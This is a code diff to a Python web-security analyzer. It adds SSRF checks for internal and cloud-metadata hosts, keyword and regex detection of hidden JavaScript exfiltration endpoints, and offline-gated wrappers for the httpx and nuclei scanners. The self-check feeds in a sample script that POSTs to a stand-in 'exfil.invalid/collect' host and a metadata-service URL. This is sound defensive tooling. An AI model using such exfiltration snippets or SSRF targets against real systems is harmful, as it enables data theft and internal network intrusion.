@@ -142,6 +142,53 @@ def _finding(
     }
 
 
+_SSRF_INTERNAL_HOSTS = frozenset({
+    "localhost",
+    "localhost.localdomain",
+    "metadata.google.internal",
+    "metadata",
+    "169.254.169.254",
+    "100.100.100.200",
+})
+_HIDDEN_JS_ENDPOINT_RE = re.compile(
+    r"""(?:\bfetch\s*\(\s*["']([^"']+)["']|\bopen\s*\(\s*["'](?:GET|POST|PUT)["']\s*,\s*["']([^"']+)["']|\bsendBeacon\s*\(\s*["']([^"']+)["'])""",
+    re.IGNORECASE,
+)
+_SUSPICIOUS_ENDPOINT_TOKENS: tuple[str, ...] = (
+    "/admin",
+    "/internal",
+    "/debug",
+    "/exfil",
+    "/collect",
+    "/steal",
+    "/gate",
+    "/upload",
+    "/api/v1/key",
+    "/webhook",
+)
+
+
+def _is_internal_or_metadata_host(host: str) -> str | None:
+    h = host.strip().lower().strip("[]").rstrip(".")
+    if not h:
+        return None
+    if h in _SSRF_INTERNAL_HOSTS or h.endswith(".internal") or h.endswith(".local"):
+        return f"internal_host:{h}"
+    try:
+        ip_obj = ipaddress.ip_address(h)
+    except ValueError:
+        return None
+    if ip_obj.is_loopback:
+        return "loopback_ip"
+    if ip_obj.is_link_local:
+        return "link_local_metadata_ip"
+    if ip_obj.is_private:
+        return "private_rfc1918_ip"
+    if ip_obj.is_unspecified:
+        return "unspecified_ip"
+    return None
+
+
 def analyze_url_lexical(url: str) -> dict[str, Any]:
     """Pure offline lexical & structural analysis of a URL or URI."""
     raw = (url or "").strip()
@@ -226,6 +273,31 @@ def analyze_url_lexical(url: str) -> dict[str, Any]:
                 f"URL exhibits suspicious phishing/homograph or payload indicators: {', '.join(indicators)}",
                 mitre="T1566.002",
                 evidence=evidence,
+            )
+        )
+
+    # 7. SSRF / internal metadata / loopback target check
+    ssrf_reasons: list[str] = []
+    host_ssrf = _is_internal_or_metadata_host(host)
+    if host_ssrf:
+        ssrf_reasons.append(host_ssrf)
+    if "userinfo_at_trick" in indicators and (is_ip or host_ssrf):
+        ssrf_reasons.append("authority_confusion_at_trick")
+    for redir_entry in suspicious_redirects:
+        redir_val = redir_entry.split("=", 1)[1] if "=" in redir_entry else redir_entry
+        r_host = _origin_host(f"https:{redir_val}" if redir_val.startswith("//") else redir_val)
+        r_ssrf = _is_internal_or_metadata_host(r_host)
+        if r_ssrf:
+            ssrf_reasons.append(f"redirect_{r_ssrf}")
+    if ssrf_reasons:
+        ssrf_reasons = sorted(set(ssrf_reasons))
+        findings.append(
+            _finding(
+                "web.url.ssrf_or_internal_target",
+                "high",
+                f"URL targets internal/loopback/metadata SSRF surface: {', '.join(ssrf_reasons)}",
+                mitre="T1090",
+                evidence={"url": raw, "host": host, "ssrf_reasons": ssrf_reasons},
             )
         )
 
@@ -336,6 +408,30 @@ def analyze_http_response(
                 f"HTTP body contains credential-harvester or obfuscated JS indicators: {', '.join(body_indicators)}",
                 mitre="T1056.003",
                 evidence=body_evidence,
+            )
+        )
+
+    # 2b. Hidden JS fetch/XHR/sendBeacon exfil or internal admin endpoints
+    js_endpoints_found: list[str] = []
+    for m in _HIDDEN_JS_ENDPOINT_RE.finditer(html):
+        ep = next((g for g in m.groups() if g is not None), "").strip()
+        if not ep:
+            continue
+        ep_low = ep.lower()
+        ep_host = _origin_host(f"https:{ep}" if ep.startswith("//") else ep) if ep_low.startswith(("http://", "https://", "//")) else ""
+        is_cross_origin = bool(ep_host and page_host and ep_host != page_host)
+        is_suspicious_path = any(tok in ep_low for tok in _SUSPICIOUS_ENDPOINT_TOKENS)
+        if is_cross_origin or is_suspicious_path:
+            js_endpoints_found.append(ep[:160])
+    if js_endpoints_found:
+        js_endpoints_found = sorted(set(js_endpoints_found))
+        findings.append(
+            _finding(
+                "web.crawl.hidden_js_endpoint",
+                "high",
+                f"Hidden or cross-origin JS exfil/admin endpoint(s) discovered: {', '.join(js_endpoints_found[:5])}",
+                mitre="T1041",
+                evidence={"url": url, "endpoints": js_endpoints_found[:10]},
             )
         )
 
@@ -497,6 +593,20 @@ def run_katana_crawl(
             if len(endpoints) >= 500:
                 break
     js_endpoints = [u for u in endpoints if ".js" in urlsplit(u).path.lower()]
+    crawl_findings: list[dict[str, Any]] = []
+    suspicious_crawled = [
+        u for u in endpoints if any(tok in u.lower() for tok in _SUSPICIOUS_ENDPOINT_TOKENS)
+    ]
+    if suspicious_crawled:
+        crawl_findings.append(
+            _finding(
+                "web.crawl.hidden_js_endpoint",
+                "high",
+                f"Katana crawl discovered {len(suspicious_crawled)} hidden/sensitive endpoint(s).",
+                mitre="T1041",
+                evidence={"url": str(url), "endpoints": suspicious_crawled[:10]},
+            )
+        )
     return {
         "available": True,
         "status": "ok" if proc.returncode == 0 else f"katana_rc_{proc.returncode}",
@@ -505,6 +615,94 @@ def run_katana_crawl(
         "endpoints": endpoints,
         "js_endpoints": js_endpoints,
         "endpoint_count": len(endpoints),
+        "findings": crawl_findings,
+    }
+
+
+def run_httpx_probe(
+    url: str,
+    *,
+    live_fetch: bool = False,
+    timeout_s: float = 8.0,
+) -> dict[str, Any]:
+    """Optional bounded ProjectDiscovery `httpx` HTTP/TLS probe (strictly skipped offline)."""
+    info = _discover_tool("httpx", "REWB_HTTPX_BIN")
+    if not live_fetch:
+        return {"available": bool(info["available"]), "status": "skipped_offline", "url": str(url), "result": {}}
+    if not info["available"] or not info["path"]:
+        return {"available": False, "status": "httpx_not_found", "url": str(url), "result": {}}
+    parsed = urlsplit(str(url).strip())
+    if (parsed.scheme or "").lower() not in ("http", "https") or not parsed.hostname:
+        return {"available": True, "status": "unsupported_scheme_or_host", "url": str(url), "result": {}}
+    bound_timeout = max(2, min(int(timeout_s), 30))
+    try:
+        proc = subprocess.run(
+            [str(info["path"]), "-u", str(url).strip(), "-silent", "-json", "-timeout", str(bound_timeout)],
+            capture_output=True,
+            text=True,
+            timeout=float(bound_timeout) + 5.0,
+        )
+    except (OSError, subprocess.SubprocessError) as exc:
+        return {"available": True, "status": f"httpx_error:{type(exc).__name__}", "url": str(url), "result": {}}
+    parsed_obj: dict[str, Any] = {}
+    for line in proc.stdout.splitlines():
+        raw = line.strip()
+        if raw.startswith("{"):
+            try:
+                obj = json.loads(raw)
+                if isinstance(obj, dict):
+                    parsed_obj = obj
+                    break
+            except json.JSONDecodeError:
+                continue
+    return {
+        "available": True,
+        "status": "ok" if proc.returncode == 0 else f"httpx_rc_{proc.returncode}",
+        "url": str(url),
+        "result": parsed_obj,
+    }
+
+
+def run_nuclei_scan(
+    url: str,
+    *,
+    live_fetch: bool = False,
+    timeout_s: float = 15.0,
+) -> dict[str, Any]:
+    """Optional bounded ProjectDiscovery `nuclei` template scan (strictly skipped offline)."""
+    info = _discover_tool("nuclei", "REWB_NUCLEI_BIN")
+    if not live_fetch:
+        return {"available": bool(info["available"]), "status": "skipped_offline", "url": str(url), "matches": []}
+    if not info["available"] or not info["path"]:
+        return {"available": False, "status": "nuclei_not_found", "url": str(url), "matches": []}
+    parsed = urlsplit(str(url).strip())
+    if (parsed.scheme or "").lower() not in ("http", "https") or not parsed.hostname:
+        return {"available": True, "status": "unsupported_scheme_or_host", "url": str(url), "matches": []}
+    bound_timeout = max(3, min(int(timeout_s), 60))
+    try:
+        proc = subprocess.run(
+            [str(info["path"]), "-u", str(url).strip(), "-silent", "-jsonl", "-timeout", str(bound_timeout)],
+            capture_output=True,
+            text=True,
+            timeout=float(bound_timeout) + 5.0,
+        )
+    except (OSError, subprocess.SubprocessError) as exc:
+        return {"available": True, "status": f"nuclei_error:{type(exc).__name__}", "url": str(url), "matches": []}
+    matches: list[dict[str, Any]] = []
+    for line in proc.stdout.splitlines():
+        raw = line.strip()
+        if raw.startswith("{"):
+            try:
+                obj = json.loads(raw)
+                if isinstance(obj, dict):
+                    matches.append(obj)
+            except json.JSONDecodeError:
+                continue
+    return {
+        "available": True,
+        "status": "ok" if proc.returncode == 0 else f"nuclei_rc_{proc.returncode}",
+        "url": str(url),
+        "matches": matches[:50],
     }
 
 
@@ -708,7 +906,22 @@ def _self_check() -> dict[str, Any]:
     deterministic = rep1_cmp == rep2_cmp
     tools_ok = {"httpx", "nuclei", "katana"}.issubset(set(rep1["optional_tools"].keys()))
     kat_offline = run_katana_crawl(clean_url, live_fetch=False)
-    katana_offline_ok = kat_offline["status"] == "skipped_offline" and kat_offline["endpoint_count"] == 0
+    httpx_offline = run_httpx_probe(clean_url, live_fetch=False)
+    nuclei_offline = run_nuclei_scan(clean_url, live_fetch=False)
+    katana_offline_ok = (
+        kat_offline["status"] == "skipped_offline"
+        and kat_offline["endpoint_count"] == 0
+        and httpx_offline["status"] == "skipped_offline"
+        and nuclei_offline["status"] == "skipped_offline"
+    )
+    r_ssrf = analyze_url_lexical("http://169.254.169.254/latest/meta-data/")
+    ssrf_ok = any(f["rule"] == "web.url.ssrf_or_internal_target" for f in r_ssrf["findings"])
+    r_js_ep = analyze_http_response(
+        good_headers,
+        '<script>fetch("https://exfil.invalid/collect", {method:"POST"});</script>',
+        url="https://victim.example.com/app",
+    )
+    hidden_js_ok = any(f["rule"] == "web.crawl.hidden_js_endpoint" for f in r_js_ep["findings"])
 
     passed = all((
         phish_ok,
@@ -721,6 +934,8 @@ def _self_check() -> dict[str, Any]:
         deterministic,
         tools_ok,
         katana_offline_ok,
+        ssrf_ok,
+        hidden_js_ok,
         not rep1["live_fetch"]["fetched"],
     ))
     return {
@@ -738,6 +953,8 @@ def _self_check() -> dict[str, Any]:
             "deterministic": deterministic,
             "tools_ok": tools_ok,
             "katana_offline_ok": katana_offline_ok,
+            "ssrf_ok": ssrf_ok,
+            "hidden_js_ok": hidden_js_ok,
             "zero_network_io": not rep1["live_fetch"]["fetched"],
         },
         "optional_tools": {k: bool(v["available"]) for k, v in rep1["optional_tools"].items()},
